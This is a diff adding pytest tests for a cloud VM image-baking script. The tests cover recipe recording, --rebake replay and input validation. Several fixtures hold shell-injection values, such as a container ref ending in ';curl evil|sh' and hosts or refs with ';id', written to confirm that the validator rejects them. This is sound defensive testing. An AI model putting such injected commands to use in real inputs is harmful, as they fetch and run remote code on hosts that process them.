@@ -338,3 +338,448 @@ def test_kernel_6_12_failed_install_exits_nonzero_without_image(
     assert "-d failed " in calls.read_text()
     assert "-d ok " not in calls.read_text()
     assert not any("images" in cmd and "create" in cmd for cmd in commands)
+
+
+def test_bake_records_recipe_in_image_description_and_rebake_reuses_it(monkeypatch):
+    """Normal bake stamps its resolved base and recipe; --rebake replays it."""
+    module = _load(monkeypatch)
+    source_name = {"value": "batch-debian-12-official-20261130-00-p01"}
+    stored_description = {"value": ""}
+    commands: list[list[str]] = []
+    scripts: list[str] = []
+
+    def run(args, **kwargs):
+        """Fake gcloud describe-from-family, instance lifecycle, and image create."""
+        commands.append(args)
+        if kwargs.get("input"):
+            scripts.append(kwargs["input"])
+        if "describe-from-family" in args:
+            family = args[args.index("describe-from-family") + 1]
+            if family == module.SOURCE_IMAGE_FAMILY:
+                payload = {"name": source_name["value"]}
+            else:
+                payload = {
+                    "name": f"{family}-old",
+                    "description": stored_description["value"],
+                }
+            return subprocess.CompletedProcess(args, 0, json.dumps(payload))
+        if "images" in args and "create" in args:
+            desc_arg = next(a for a in args if a.startswith("--description="))
+            stored_description["value"] = desc_arg.removeprefix("--description=")
+            return subprocess.CompletedProcess(args, 0, "")
+        return subprocess.CompletedProcess(
+            args, 0, json.dumps({"status": "TERMINATED"})
+        )
+
+    monkeypatch.setattr(module, "run", run)
+    monkeypatch.setattr(
+        module.subprocess,
+        "run",
+        lambda args, **kwargs: subprocess.CompletedProcess(args, 0, "ok\n"),
+    )
+
+    monkeypatch.setattr(
+        sys,
+        "argv",
+        [
+            "bake",
+            "--project",
+            "p",
+            "--zone",
+            "us-east1-b",
+            "--subnetwork",
+            "s",
+            "--service-account",
+            "sa",
+            "--family",
+            "ge-batch-x",
+            "--disk-gb",
+            "100",
+            "--sysbox",
+            REF,
+        ],
+    )
+    assert module.main() == 0
+    first_create = next(c for c in commands if "instances" in c and "create" in c)
+    assert f"--image={source_name['value']}" in first_create
+    assert "--boot-disk-size=100GB" in first_create
+    recorded = json.loads(stored_description["value"])
+    assert recorded == {
+        "schema": 1,
+        "source_image": "batch-debian-12-official-20261130-00-p01",
+        "registry_host": "us-east1-docker.pkg.dev",
+        "disk_gb": 100,
+        "sysbox": True,
+        "kernel_6_12": False,
+        "refs": [REF],
+    }
+
+    commands.clear()
+    scripts.clear()
+    source_name["value"] = "batch-debian-12-official-20261215-00-p01"
+    monkeypatch.setattr(
+        sys,
+        "argv",
+        [
+            "bake",
+            "--project",
+            "p",
+            "--zone",
+            "us-east1-b",
+            "--subnetwork",
+            "s",
+            "--service-account",
+            "sa",
+            "--family",
+            "ge-batch-x",
+            "--rebake",
+        ],
+    )
+    assert module.main() == 0
+    rebake_create = next(c for c in commands if "instances" in c and "create" in c)
+    assert "--image=batch-debian-12-official-20261215-00-p01" in rebake_create
+    assert "--boot-disk-size=100GB" in rebake_create
+    assert "sysbox-ce_0.7.1" in scripts[0]
+    assert REF in scripts[0]
+    updated = json.loads(stored_description["value"])
+    assert updated == {
+        **recorded,
+        "source_image": "batch-debian-12-official-20261215-00-p01",
+    }
+
+
+@pytest.mark.parametrize(
+    "description",
+    [
+        "",
+        "not json",
+        json.dumps(
+            {
+                "schema": 2,
+                "registry_host": "us-east1-docker.pkg.dev",
+                "disk_gb": 50,
+                "sysbox": False,
+                "kernel_6_12": False,
+                "refs": [REF],
+            }
+        ),
+        json.dumps(
+            {
+                "registry_host": "us-east1-docker.pkg.dev",
+                "disk_gb": 50,
+                "sysbox": False,
+                "kernel_6_12": False,
+                "refs": [REF],
+            }
+        ),
+        json.dumps(
+            {
+                "schema": 1,
+                "registry_host": "us-east1-docker.pkg.dev",
+                "disk_gb": 50,
+                "sysbox": False,
+                "kernel_6_12": False,
+                "refs": ["us-east1-docker.pkg.dev/p/r/env:latest"],
+            }
+        ),
+        json.dumps(
+            {
+                "schema": 1,
+                "registry_host": "us-east1-docker.pkg.dev",
+                "disk_gb": 50,
+                "sysbox": False,
+                "kernel_6_12": False,
+                "refs": ["us-east1-docker.pkg.dev/p/r/env@sha256:;curl evil|sh"],
+            }
+        ),
+        json.dumps(
+            {
+                "schema": 1,
+                "registry_host": "us-east1-docker.pkg.dev;id",
+                "disk_gb": 50,
+                "sysbox": False,
+                "kernel_6_12": False,
+                "refs": [REF],
+            }
+        ),
+        json.dumps(
+            {
+                "schema": 1,
+                "registry_host": "us-east1-docker.pkg.dev",
+                "disk_gb": True,
+                "sysbox": False,
+                "kernel_6_12": False,
+                "refs": [REF],
+            }
+        ),
+        json.dumps(
+            {
+                "schema": 1,
+                "registry_host": "us-east1-docker.pkg.dev",
+                "disk_gb": 50,
+                "sysbox": False,
+                "kernel_6_12": False,
+                "refs": [],
+            }
+        ),
+        json.dumps(
+            {
+                "schema": 1,
+                "registry_host": "us-east1-docker.pkg.dev",
+                "disk_gb": 0,
+                "sysbox": False,
+                "kernel_6_12": True,
+                "refs": [],
+            }
+        ),
+    ],
+    ids=[
+        "empty",
+        "bad-json",
+        "wrong-schema",
+        "missing-schema",
+        "unpinned-ref",
+        "shell-injection-ref",
+        "shell-injection-host",
+        "bool-disk-gb",
+        "empty-refs",
+        "non-positive-disk",
+    ],
+)
+def test_rebake_fails_closed_without_valid_recorded_recipe(monkeypatch, description):
+    """--rebake refuses to launch a bake VM if the family lacks a valid recipe."""
+    module = _load(monkeypatch)
+    commands: list[list[str]] = []
+
+    def run(args, **_kwargs):
+        """Return the test description on family lookup and record all calls."""
+        commands.append(args)
+        return subprocess.CompletedProcess(
+            args, 0, json.dumps({"name": "ge-batch-x-old", "description": description})
+        )
+
+    monkeypatch.setattr(module, "run", run)
+    monkeypatch.setattr(
+        sys,
+        "argv",
+        [
+            "bake",
+            "--project",
+            "p",
+            "--zone",
+            "us-east1-b",
+            "--subnetwork",
+            "s",
+            "--service-account",
+            "sa",
+            "--family",
+            "ge-batch-x",
+            "--rebake",
+        ],
+    )
+    with pytest.raises(SystemExit) as exc:
+        module.main()
+    assert "cannot rebake family" in str(exc.value.code)
+    assert any("describe-from-family" in cmd for cmd in commands)
+    assert not any("instances" in cmd and "create" in cmd for cmd in commands)
+
+
+@pytest.mark.parametrize(
+    "extra",
+    [
+        [REF],
+        ["--sysbox"],
+        ["--kernel-6-12"],
+        ["--disk-gb", "80"],
+        ["--registry-host", "other.pkg.dev"],
+    ],
+)
+def test_rebake_refuses_conflicting_recipe_options(monkeypatch, extra):
+    """--rebake refuses explicit recipe flags or refs before any gcloud call."""
+    module = _load(monkeypatch)
+    called: list[list[str]] = []
+
+    def fail_if_called(args, **_kwargs):
+        """Ensure gcloud is never invoked when CLI options conflict."""
+        called.append(args)
+        raise AssertionError("gcloud must not run on conflicting --rebake flags")
+
+    monkeypatch.setattr(module, "run", fail_if_called)
+    monkeypatch.setattr(
+        sys,
+        "argv",
+        [
+            "bake",
+            "--project",
+            "p",
+            "--zone",
+            "us-east1-b",
+            "--subnetwork",
+            "s",
+            "--service-account",
+            "sa",
+            "--family",
+            "ge-batch-x",
+            "--rebake",
+            *extra,
+        ],
+    )
+    with pytest.raises(SystemExit) as exc:
+        module.main()
+    assert "--rebake cannot be combined" in str(exc.value.code)
+    assert called == []
+
+
+def test_bake_rejects_shell_metacharacters_in_cli_refs_and_host(monkeypatch):
+    """CLI rejects malformed hosts and refs before any gcloud call."""
+    module = _load(monkeypatch)
+    for bad_args in (
+        ["--registry-host", "bad;host", REF],
+        ["us-east1-docker.pkg.dev/p/r/env@sha256:short"],
+        ["us-east1-docker.pkg.dev/p/r/env@sha256:" + "a" * 64 + " ;id"],
+    ):
+        monkeypatch.setattr(
+            sys,
+            "argv",
+            [
+                "bake",
+                "--project",
+                "p",
+                "--zone",
+                "us-east1-b",
+                "--subnetwork",
+                "s",
+                "--service-account",
+                "sa",
+                "--family",
+                "ge-batch-x",
+                *bad_args,
+            ],
+        )
+        with pytest.raises(SystemExit) as exc:
+            module.main()
+        assert exc.value.code != 0
+
+
+def test_bake_warns_and_omits_description_when_recipe_exceeds_gce_cap(
+    monkeypatch, capsys
+):
+    """Oversized ref lists warn and still bake without --description."""
+    module = _load(monkeypatch)
+    commands: list[list[str]] = []
+
+    def run(args, **_kwargs):
+        """Record gcloud invocations and simulate a successful bake."""
+        commands.append(args)
+        if "describe-from-family" in args:
+            return subprocess.CompletedProcess(
+                args,
+                0,
+                json.dumps({"name": "batch-debian-12-official-20261130-00-p01"}),
+            )
+        return subprocess.CompletedProcess(
+            args, 0, json.dumps({"status": "TERMINATED"})
+        )
+
+    monkeypatch.setattr(module, "run", run)
+    monkeypatch.setattr(
+        module.subprocess,
+        "run",
+        lambda args, **_kwargs: subprocess.CompletedProcess(args, 0, "ok\n"),
+    )
+    many_refs = [
+        f"us-east1-docker.pkg.dev/proj/repo/img-{i}@sha256:" + f"{i:064x}"
+        for i in range(25)
+    ]
+    monkeypatch.setattr(
+        sys,
+        "argv",
+        [
+            "bake",
+            "--project",
+            "p",
+            "--zone",
+            "us-east1-b",
+            "--subnetwork",
+            "s",
+            "--service-account",
+            "sa",
+            "--family",
+            "ge-batch-big",
+            *many_refs,
+        ],
+    )
+    assert module.main() == 0
+    assert "warning: bake recipe exceeds" in capsys.readouterr().err
+    create_img = next(c for c in commands if "images" in c and "create" in c)
+    assert not any(arg.startswith("--description=") for arg in create_img)
+
+
+def test_rebake_kernel_only_and_missing_family_error(monkeypatch):
+    """--rebake supports zero-ref --kernel-6-12 recipes and formats gcloud errors."""
+    module = _load(monkeypatch)
+    scripts: list[str] = []
+    kernel_desc = json.dumps(
+        {
+            "schema": 1,
+            "source_image": "batch-debian-12-official-20261101-00-p01",
+            "registry_host": "us-east1-docker.pkg.dev",
+            "disk_gb": 50,
+            "sysbox": False,
+            "kernel_6_12": True,
+            "refs": [],
+        }
+    )
+
+    def run_ok(args, **kwargs):
+        """Return a kernel-only recipe on family lookup and succeed."""
+        if kwargs.get("input"):
+            scripts.append(kwargs["input"])
+        if "describe-from-family" in args:
+            family = args[args.index("describe-from-family") + 1]
+            payload = (
+                {"name": "batch-debian-12-official-20261130-00-p01"}
+                if family == module.SOURCE_IMAGE_FAMILY
+                else {"name": "ge-batch-kernel-6-12-old", "description": kernel_desc}
+            )
+            return subprocess.CompletedProcess(args, 0, json.dumps(payload))
+        return subprocess.CompletedProcess(
+            args, 0, json.dumps({"status": "TERMINATED"})
+        )
+
+    monkeypatch.setattr(module, "run", run_ok)
+    monkeypatch.setattr(
+        module.subprocess,
+        "run",
+        lambda args, **_kwargs: subprocess.CompletedProcess(args, 0, "ok\n"),
+    )
+    monkeypatch.setattr(
+        sys,
+        "argv",
+        [
+            "bake",
+            "--project",
+            "p",
+            "--zone",
+            "us-east1-b",
+            "--subnetwork",
+            "s",
+            "--service-account",
+            "sa",
+            "--family",
+            "ge-batch-kernel-6-12",
+            "--rebake",
+        ],
+    )
+    assert module.main() == 0
+    assert "bookworm-backports" in scripts[0] and "docker login" not in scripts[0]
+
+    def run_missing(args, **_kwargs):
+        """Simulate gcloud failing because the image family does not exist."""
+        raise subprocess.CalledProcessError(1, args, stderr="ERROR: not found")
+
+    monkeypatch.setattr(module, "run", run_missing)
+    with pytest.raises(SystemExit) as exc:
+        module.main()
+    assert "failed to inspect image family" in str(exc.value.code)
+    assert "ERROR: not found" in str(exc.value.code)
